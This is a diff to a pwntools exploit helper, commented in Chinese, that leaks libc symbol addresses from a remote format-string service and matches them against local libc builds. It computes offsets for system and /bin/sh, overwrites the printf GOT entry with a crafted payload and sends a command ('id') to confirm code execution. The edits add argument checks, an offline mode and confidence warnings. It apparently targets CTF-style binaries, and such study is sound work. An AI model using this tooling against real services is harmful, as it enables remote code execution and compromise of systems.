@@ -24,7 +24,7 @@ import sys
 import time
 import urllib.request
 
-from pwn import ELF, context, remote, p32, p64, u32, u64
+from pwn import ELF, remote, p32, p64
 
 DEFAULT_SYMS = ["printf", "read", "puts", "alarm", "__libc_start_main", "sprintf"]
 ROOTS = [
@@ -61,7 +61,13 @@ def leak_sym(io, sym, got, pad, idx, bits, prompt):
         data = io.recvuntil(prompt, timeout=3) if prompt else io.recv(timeout=2)
     except Exception:
         return None
-    seg = data.split(b"Repeater:", 1)[-1]
+    # 先剥掉末尾的 prompt，再按 Repeater: 切分（仅当存在时）；
+    # 否则 --prompt 本身就是 "Repeater:" 时切分结果恒为空
+    seg = data
+    if prompt and seg.endswith(prompt):
+        seg = seg[:-len(prompt)]
+    if b"Repeater:" in seg:
+        seg = seg.split(b"Repeater:", 1)[-1]
     n = 4 if bits == 32 else 6
     if len(seg) < n:
         return None
@@ -104,7 +110,9 @@ def score(symoffs, ref_sym, diffs):
 
 
 def local_candidates(roots, elf, ref_sym, diffs):
+    """返回 (候选列表, 因比对符号不足 3 个而跳过的 libc 数)。"""
     out = []
+    skipped_few = 0
     for p in iter_libcs(roots):
         try:
             lib = ELF(p, checksec=False)
@@ -115,6 +123,8 @@ def local_candidates(roots, elf, ref_sym, diffs):
             symoffs = {s: lib.sym[s] for s in (ref_sym, *diffs)
                        if s in lib.symbols}
             m, t = score(symoffs, ref_sym, diffs)
+            if t < 3:
+                skipped_few += 1
             if t >= 3:
                 sys_off = lib.sym.get("system")
                 binsh = next(lib.search(b"/bin/sh"), None)
@@ -127,7 +137,7 @@ def local_candidates(roots, elf, ref_sym, diffs):
         except Exception:
             pass
     out.sort(key=lambda x: (x["ratio"], x["matches"]), reverse=True)
-    return out
+    return out, skipped_few
 
 
 def rip_candidates(vals, ref_sym, diffs):
@@ -186,7 +196,16 @@ def brute_d(args, elf, values):
     if "printf" not in elf.got:
         print("[brute-d] 二进制没有 printf GOT")
         return None
-    start, end, step = [int(x, 0) for x in args.brute_d.split(":")]
+    parts = args.brute_d.split(":")
+    try:
+        if len(parts) != 3:
+            raise ValueError("需要恰好三段 start:end:step")
+        start, end, step = [int(x, 0) for x in parts]
+        if step == 0:
+            raise ValueError("step 不能为 0")
+    except ValueError as e:
+        print(f"[brute-d] --brute-d 格式错误：{e}（应为 start:end:step，如 -0xf000:-0xd000:0x10）")
+        return None
     prompt = args.prompt.encode()
     for D in range(start, end, step):
         try:
@@ -198,6 +217,10 @@ def brute_d(args, elf, values):
                 io.close(); continue
             target = (ref + D) & 0xffffffff
             payload = build_write32(target, elf.got["printf"], 9)
+            if payload is None:
+                print(f"[brute-d] D={hex(D)} 无法构造写入 payload，停止")
+                io.close()
+                return None
             io.sendline(payload)
             time.sleep(0.25)
             io.sendline(b";echo __OK__; id")
@@ -230,8 +253,8 @@ def main():
         pass
     ap = argparse.ArgumentParser(description="远程 libc 指纹")
     ap.add_argument("binary")
-    ap.add_argument("--host", required=True)
-    ap.add_argument("--port", type=int, required=True)
+    ap.add_argument("--host", help="联网泄漏时必填；--values 离线复算可不给")
+    ap.add_argument("--port", type=int, help="联网泄漏时必填；--values 离线复算可不给")
     ap.add_argument("--ssl", action="store_true")
     ap.add_argument("--sni", default="")
     ap.add_argument("--prompt", default="Please tell me:")
@@ -245,6 +268,10 @@ def main():
     ap.add_argument("--values", default="",
                     help='离线指纹，如 "printf=0x...,read=0x...,puts=0x..."')
     args = ap.parse_args()
+    # --host/--port 只在需要联网时必填（泄漏或 --brute-d）；纯离线复算不用给
+    needs_net = not args.values or bool(args.brute_d)
+    if needs_net and (args.host is None or args.port is None):
+        ap.error("--host/--port 在联网模式下必填（离线 --values 复算可不给）")
     args.symbols = [s.strip() for s in args.symbols.split(",") if s.strip()]
 
     elf = ELF(args.binary, checksec=False)
@@ -256,7 +283,11 @@ def main():
             if "=" not in item:
                 continue
             k, v = item.split("=", 1)
-            vals[k.strip()] = int(v, 0)
+            try:
+                vals[k.strip()] = int(v, 0)
+            except ValueError:
+                print(f"[-] --values 格式错误：{item!r} 应为 name=0x... 形式", file=sys.stderr)
+                sys.exit(2)
     else:
         try:
             vals = collect(args, elf)
@@ -274,10 +305,12 @@ def main():
         print(f"[diff] {s:18s} {d:+#x}" if d >= 0 else f"[diff] {s:18s} {d:#x}")
 
     roots = args.libc_dir + ROOTS
-    local = local_candidates(roots, elf, ref_sym, diffs)
+    local, skipped_few = local_candidates(roots, elf, ref_sym, diffs)
     rip = [] if args.no_rip else rip_candidates(vals, ref_sym, diffs)
 
     print("\n[本地候选]")
+    if not local and skipped_few:
+        print("  （比对符号不足 3 个，未做本地匹配）")
     for c in local[:5]:
         sys_s = hex(c["system"]) if c["system"] else None
         bin_s = hex(c["binsh"]) if c["binsh"] else None
@@ -292,9 +325,26 @@ def main():
             print(f"    system={c['system']} binsh={c['binsh']} "
                   f"D={c['D']:+#x}" if c['D'] is not None else "    D=None")
 
-    best = local[0] if local else (rip[0] if rip else None)
-    if best and best.get("D") is not None:
+    # 选推荐 D：本地候选只在 ratio 达标（>=0.8）或明显高于 rip 时优先，
+    # 否则用 rip 最高的；并跳过 D 为 None 的候选（取第一个 D 非空的）
+    def _with_d(cands):
+        return next((c for c in cands if c.get("D") is not None), None)
+
+    local_best = _with_d(local)
+    rip_best = _with_d(rip)
+    best = None
+    if local_best and (local_best["ratio"] >= 0.8
+                       or (rip_best and local_best["ratio"] - rip_best["ratio"] >= 0.2)):
+        best = local_best
+    elif rip_best:
+        best = rip_best
+    elif local_best:
+        best = local_best
+    if best:
         print(f"\n[result] 推荐 D = {best['D']:+#x}（system - {ref_sym}）")
+        if best["ratio"] < 1:
+            print(f"[!] 置信度不足：ratio={best['ratio']:.2f} "
+                  f"({best['matches']}/{best['compared']})，D 仅供参考，写 GOT 前请核对")
         if elf.bits == 32:
             print(f"[hint] REMOTE_D={best['D']:+#x} 或用于 32 位 GOT 写")
 
